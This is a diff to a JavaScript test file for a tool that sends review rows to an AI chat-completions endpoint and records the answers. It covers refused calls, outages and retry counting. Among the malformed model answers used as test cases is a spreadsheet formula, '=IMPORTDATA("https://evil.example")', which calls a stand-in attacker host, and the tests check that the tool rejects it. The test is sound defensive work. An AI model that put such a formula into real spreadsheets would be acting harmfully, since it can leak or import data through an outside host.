@@ -72,6 +72,7 @@ console.log('a waiting row is answered and filed in one run');
   const err = t.run();
   check('the run succeeds', err === '');
   check('one call, to chat/completions, with one slash whatever the setting ends in', t.calls.length === 1 && t.calls[0].url === 'https://ai.example.com/v1/chat/completions');
+  check('it sends no sampling settings, which Google is retiring', Object.keys(t.calls[0].body).sort().join() === 'messages,model');
   check('it sends the row\'s prompt, the model and the key', t.calls[0].body.messages[0].content === 'prompt for aaa' && t.calls[0].body.model === 'a-model' && t.calls[0].options.headers.Authorization === 'Bearer ' + KEY);
   check('the harvest got the answer', t.filed.length === 1 && t.filed[0].rawContent === NOTHING_FOUND && t.filed[0].commitSha === 'aaa');
   check('the row ends HARVESTED', t.status(1) === 'HARVESTED');
@@ -114,8 +115,7 @@ for (const [name, response] of [
   ['prose', () => says('Looks good to me.')],
   ['a formula', () => says('=IMPORTDATA("https://evil.example")')],
   ['a JSON list', () => says('[]')],
-  ['a cut-off answer', () => says(NOTHING_FOUND, 'length')],
-  ['a refused prompt', () => geminiError(400, 'Request payload is too large')]
+  ['a cut-off answer', () => says(NOTHING_FOUND, 'length')]
 ]) {
   const t = setup({ review: [row('aaa')], model: response });
   const err = t.run();
@@ -152,6 +152,19 @@ for (const [name, response] of [
   check('a non-https address is refused before the key is sent', (() => { const u = setup({ review: [row('a')], props: { AI_BASE_URL: 'http://ai.example.com' } }); return /https/.test(u.run()) && u.calls.length === 0; })());
 }
 
+console.log('a refused call is the row\'s fault only if the model answers something else');
+{
+  const t = setup({ review: [row('aaa'), row('bbb')], model: (prompt) => (prompt.includes('aaa') ? geminiError(400, 'Request payload is too large') : says(prompt.includes('bbb') ? NOTHING_FOUND : '{"ok": true}')) });
+  const err = t.run();
+  check('one bad prompt: RETRY_1, and the next row is still answered', err === '' && t.status(1) === 'RETRY_1' && t.status(2) === 'HARVESTED');
+}
+{
+  const t = setup({ review: [row('aaa'), row('bbb')], model: () => geminiError(400, 'Unknown setting') });
+  let err;
+  for (let i = 0; i < 4; i++) err = t.run();
+  check('every call refused: no attempts used however often, and the run fails saying why', t.calls.length === 8 && t.status(1) === 'READY' && t.status(2) === 'READY' && /could not be called \(HTTP 400: Unknown setting\)/.test(err));
+}
+
 console.log('rate limits and outages leave rows waiting');
 {
   const t = setup({ review: [row('aaa'), row('bbb')], model: () => http(429, { error: { message: 'quota' } }) });
@@ -160,12 +173,12 @@ console.log('rate limits and outages leave rows waiting');
 {
   const t = setup({ review: [row('a'), row('b'), row('c')], model: (p, n) => { if (n === 1) throw new Error('timed out'); return http(503, ''); } });
   for (let i = 0; i < 4; i++) t.run();
-  check('an outage never uses up attempts, and stops each run after two', t.calls.length === 8 && [1, 2, 3].every((i) => t.status(i) === 'READY'));
+  check('an outage never uses up attempts, and stops each run after one row and the test prompt', t.calls.length === 8 && [1, 2, 3].every((i) => t.status(i) === 'READY'));
 }
 {
   const t = setup({ review: [row('aaa'), row('bbb')], model: (prompt) => (prompt.includes('aaa') ? http(500, '') : says(NOTHING_FOUND)) });
   t.run();
-  check('a 500 for one row while another is answered counts against that row', t.status(1) === 'RETRY_1' && t.status(2) === 'HARVESTED');
+  check('a 500 for one row while the model answers others counts against that row', t.status(1) === 'RETRY_1' && t.status(2) === 'HARVESTED');
 }
 
 console.log('a run is bounded');
